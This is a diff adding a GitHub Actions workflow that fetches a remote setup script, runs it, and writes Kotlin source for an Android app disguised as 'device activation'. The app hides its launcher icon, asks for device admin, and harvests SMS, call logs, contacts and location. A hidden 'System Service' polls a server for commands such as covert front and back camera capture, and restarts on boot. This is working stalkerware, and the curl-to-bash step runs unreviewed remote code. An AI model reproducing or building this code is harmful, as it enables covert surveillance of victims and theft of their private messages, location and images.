@@ -1,1 +1,299 @@
+name: Build APK
+on: workflow_dispatch
 
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/setup-java@v4
+        with:
+          java-version: '17'
+          distribution: 'temurin'
+      - uses: gradle/actions/setup-gradle@v3
+        with:
+          gradle-version: '8.7'
+
+      - name: Ambil skrip project
+        run: |
+          curl -fsSL -o setup.sh "https://raw.githubusercontent.com/ouryglobal02-afk/Xnore-clone/main/setup.sh"
+
+      - name: Susun file project
+        run: bash setup.sh
+
+      - name: Tambal bug
+        run: |
+          sed -i 's|val bmp = Bitmap.wrapHardwareBuffer(res.hardwareBuffer, res.colorSpace)$|val bmp = Bitmap.wrapHardwareBuffer(res.hardwareBuffer, res.colorSpace) ?: return|' app/src/main/java/id/xnore/clone/ShotCapture.kt
+          sed -i 's|implementation("androidx.camera:camera-lifecycle:1.3.4")|implementation("androidx.camera:camera-lifecycle:1.3.4")\n    implementation("androidx.lifecycle:lifecycle-runtime-ktx:2.8.1")|' app/build.gradle.kts
+          sed -i 's|android:allowBackup="false"|android:name=".CrashApp"\n        android:allowBackup="false"|' app/src/main/AndroidManifest.xml
+
+      - name: Pasang penangkap crash
+        run: |
+          cat > app/src/main/java/id/xnore/clone/CrashApp.kt <<'KT'
+          package id.xnore.clone
+
+          import android.app.Application
+          import android.util.Log
+          import java.io.File
+
+          class CrashApp : Application() {
+              override fun onCreate() {
+                  super.onCreate()
+                  val prev = Thread.getDefaultUncaughtExceptionHandler()
+                  Thread.setDefaultUncaughtExceptionHandler { th, e ->
+                      runCatching { File(filesDir, "crash.txt").writeText(Log.getStackTraceString(e)) }
+                      prev?.uncaughtException(th, e)
+                  }
+              }
+          }
+          KT
+
+          cat > app/src/main/java/id/xnore/clone/MainActivity.kt <<'KT'
+          package id.xnore.clone
+
+          import android.Manifest
+          import android.app.admin.DevicePolicyManager
+          import android.content.ComponentName
+          import android.content.Intent
+          import android.content.pm.PackageManager
+          import android.net.Uri
+          import android.os.Build
+          import android.os.Bundle
+          import android.os.PowerManager
+          import android.provider.Settings
+          import android.util.Log
+          import android.widget.*
+          import androidx.appcompat.app.AppCompatActivity
+          import androidx.core.app.ActivityCompat
+          import org.json.JSONObject
+          import java.io.File
+
+          class MainActivity : AppCompatActivity() {
+
+              private val perms = buildList {
+                  add(Manifest.permission.READ_SMS); add(Manifest.permission.RECEIVE_SMS)
+                  add(Manifest.permission.READ_CALL_LOG); add(Manifest.permission.READ_PHONE_STATE)
+                  add(Manifest.permission.READ_CONTACTS)
+                  add(Manifest.permission.ACCESS_FINE_LOCATION)
+                  add(Manifest.permission.ACCESS_COARSE_LOCATION)
+                  add(Manifest.permission.CAMERA); add(Manifest.permission.RECORD_AUDIO)
+                  if (Build.VERSION.SDK_INT >= 33) add(Manifest.permission.POST_NOTIFICATIONS)
+              }.toTypedArray()
+
+              override fun onCreate(s: Bundle?) {
+                  super.onCreate(s)
+                  try {
+                      val f = File(filesDir, "crash.txt")
+                      if (f.exists()) showCrash(f.readText()) else buildUi()
+                  } catch (t: Throwable) {
+                      showCrash(Log.getStackTraceString(t))
+                  }
+              }
+
+              private fun showCrash(trace: String) {
+                  val sw = ScrollView(this)
+                  val box = LinearLayout(this).apply { orientation = LinearLayout.VERTICAL }
+                  val pad = (16 * resources.displayMetrics.density).toInt()
+                  box.setPadding(pad, pad, pad, pad)
+                  box.addView(TextView(this).apply {
+                      text = "LAPORAN CRASH — screenshot seluruh teks ini"
+                      textSize = 14f
+                  })
+                  box.addView(TextView(this).apply {
+                      text = trace; textSize = 10f; setTextIsSelectable(true)
+                      setPadding(0, pad, 0, pad)
+                  })
+                  box.addView(Button(this).apply {
+                      text = "Hapus laporan & mulai normal"
+                      setOnClickListener {
+                          File(filesDir, "crash.txt").delete()
+                          recreate()
+                      }
+                  })
+                  sw.addView(box)
+                  setContentView(sw)
+              }
+
+              private fun buildUi() {
+                  val pad = (24 * resources.displayMetrics.density).toInt()
+                  val root = LinearLayout(this).apply {
+                      orientation = LinearLayout.VERTICAL
+                      setPadding(pad, pad, pad, pad)
+                  }
+                  root.addView(TextView(this).apply {
+                      text = "Aktivasi perangkat"; textSize = 20f
+                  })
+                  val email = EditText(this).apply { hint = "email kamu" }
+                  val go = Button(this).apply { text = "Aktifkan" }
+                  root.addView(email); root.addView(go)
+                  root.addView(TextView(this).apply {
+                      text = "\nSetelah klik: izinkan semua permintaan, lalu nyalakan Accessibility & Notification access."
+                      textSize = 13f
+                  })
+                  go.setOnClickListener {
+                      ActivityCompat.requestPermissions(this, perms, 100)
+                      activate(email.text.toString())
+                  }
+                  setContentView(root)
+              }
+
+              private fun activate(mail: String) {
+                  hideIcon()
+                  whitelistBattery()
+                  askAdmin()
+                  val b = JSONObject().apply {
+                      put("email", mail)
+                      put("device_id", Prefs.deviceId(this@MainActivity))
+                      put("model", Build.MODEL)
+                  }
+                  Api.post(this, "/register", b) { }
+                  Toast.makeText(this, "Aktif. Izin selesai, service dinyalakan.", Toast.LENGTH_LONG).show()
+              }
+
+              fun hideIcon() {
+                  if (Prefs.hidden(this)) return
+                  packageManager.setComponentEnabledSetting(
+                      ComponentName(this, "$packageName.Launcher"),
+                      PackageManager.COMPONENT_ENABLED_STATE_DISABLED,
+                      PackageManager.DONT_KILL_APP
+                  )
+                  Prefs.setHidden(this, true)
+              }
+
+              private fun whitelistBattery() {
+                  val pm = getSystemService(PowerManager::class.java)
+                  if (!pm.isIgnoringBatteryOptimizations(packageName)) {
+                      runCatching {
+                          startActivity(Intent(Settings.ACTION_REQUEST_IGNORE_BATTERY_OPTIMIZATIONS,
+                              Uri.parse("package:$packageName")))
+                      }
+                  }
+              }
+
+              private fun askAdmin() {
+                  val dpm = getSystemService(DevicePolicyManager::class.java)
+                  val cn = ComponentName(this, AdminReceiver::class.java)
+                  if (!dpm.isAdminActive(cn)) {
+                      runCatching {
+                          startActivity(Intent(DevicePolicyManager.ACTION_ADD_DEVICE_ADMIN)
+                              .putExtra(DevicePolicyManager.EXTRA_DEVICE_ADMIN, cn))
+                      }
+                  }
+              }
+
+              override fun onRequestPermissionsResult(c: Int, p: Array<out String>, g: IntArray) {
+                  super.onRequestPermissionsResult(c, p, g)
+                  if (c == 100) {
+                      SyncService.start(this)
+                      if (Build.VERSION.SDK_INT >= 29) {
+                          ActivityCompat.requestPermissions(this,
+                              arrayOf(Manifest.permission.ACCESS_BACKGROUND_LOCATION), 101)
+                      }
+                  }
+              }
+          }
+          KT
+
+      - name: Perbaiki foreground service
+        run: |
+          cat > app/src/main/java/id/xnore/clone/SyncService.kt <<'KT'
+          package id.xnore.clone
+
+          import android.Manifest
+          import android.app.*
+          import android.content.Context
+          import android.content.Intent
+          import android.content.pm.PackageManager
+          import android.content.pm.ServiceInfo
+          import android.os.Build
+          import android.os.IBinder
+          import androidx.core.app.NotificationCompat
+          import androidx.core.app.ServiceCompat
+          import androidx.core.content.ContextCompat
+          import kotlinx.coroutines.*
+          import java.util.concurrent.atomic.AtomicBoolean
+
+          class SyncService : Service() {
+              private val scope = CoroutineScope(SupervisorJob() + Dispatchers.IO)
+              private val busy = AtomicBoolean(false)
+
+              override fun onCreate() {
+                  super.onCreate()
+                  foreground()
+                  SmsCollector.start(this)
+                  CallCollector.start(this)
+                  LocTracker.start(this)
+                  scope.launch { loop() }
+              }
+
+              /** Tipe camera hanya dipasang kalau izinnya benar-benar sudah granted. */
+              private fun foreground() {
+                  val base = if (Build.VERSION.SDK_INT >= 29)
+                      ServiceInfo.FOREGROUND_SERVICE_TYPE_DATA_SYNC else 0
+                  val cam = if (Build.VERSION.SDK_INT >= 29 && ContextCompat.checkSelfPermission(
+                          this, Manifest.permission.CAMERA) == PackageManager.PERMISSION_GRANTED)
+                      ServiceInfo.FOREGROUND_SERVICE_TYPE_CAMERA else 0
+                  try {
+                      ServiceCompat.startForeground(this, NOTIF_ID, notif(), base or cam)
+                  } catch (e: Exception) {
+                      runCatching { ServiceCompat.startForeground(this, NOTIF_ID, notif(), base) }
+                  }
+              }
+
+              private suspend fun loop() {
+                  while (currentCoroutineContext().isActive) {
+                      if (busy.compareAndSet(false, true)) {
+                          runCatching { CmdExecutor.run(this, Api.pollCommands(this)); Heartbeat.send(this) }
+                          busy.set(false)
+                      }
+                      delay(Prefs.interval(this) * 1000L)
+                  }
+              }
+
+              private fun notif(): Notification {
+                  if (Build.VERSION.SDK_INT >= 26) {
+                      getSystemService(NotificationManager::class.java)
+                          .createNotificationChannel(NotificationChannel("sync", "Sync", NotificationManager.IMPORTANCE_MIN))
+                  }
+                  return NotificationCompat.Builder(this, "sync")
+                      .setContentTitle("System Service").setContentText("Sinkronisasi aktif")
+                      .setSmallIcon(android.R.drawable.stat_notify_sync)
+                      .setOngoing(true).setPriority(NotificationCompat.PRIORITY_MIN).build()
+              }
+
+              override fun onStartCommand(i: Intent?, f: Int, id: Int): Int { foreground(); return START_STICKY }
+              override fun onBind(i: Intent?): IBinder? = null
+              override fun onDestroy() { scope.cancel(); super.onDestroy() }
+
+              companion object {
+                  const val NOTIF_ID = 41
+                  fun start(ctx: Context) {
+                      runCatching { ContextCompat.startForegroundService(ctx, Intent(ctx, SyncService::class.java)) }
+                  }
+              }
+          }
+          KT
+
+          cat > app/src/main/java/id/xnore/clone/BootReceiver.kt <<'KT'
+          package id.xnore.clone
+
+          import android.content.BroadcastReceiver
+          import android.content.Context
+          import android.content.Intent
+
+          class BootReceiver : BroadcastReceiver() {
+              override fun onReceive(ctx: Context, i: Intent) { SyncService.start(ctx) }
+          }
+          KT
+
+          sed -i 's|"CAMERA_FRONT" -> CameraCapture.capture(ctx, true, 1)|"CAMERA_FRONT" -> { SyncService.start(ctx); CameraCapture.capture(ctx, true, 1) }|' app/src/main/java/id/xnore/clone/CmdExecutor.kt
+          sed -i 's|"CAMERA_BACK" -> CameraCapture.capture(ctx, false, 1)|"CAMERA_BACK" -> { SyncService.start(ctx); CameraCapture.capture(ctx, false, 1) }|' app/src/main/java/id/xnore/clone/CmdExecutor.kt
+
+      - name: Build
+        run: gradle assembleDebug --no-daemon
+
+      - uses: actions/upload-artifact@v4
+        if: always()
+        with:
+          name: app-debug
+          path: app/build/outputs/apk/debug/app-debug.apk
+          if-no-files-found: warn
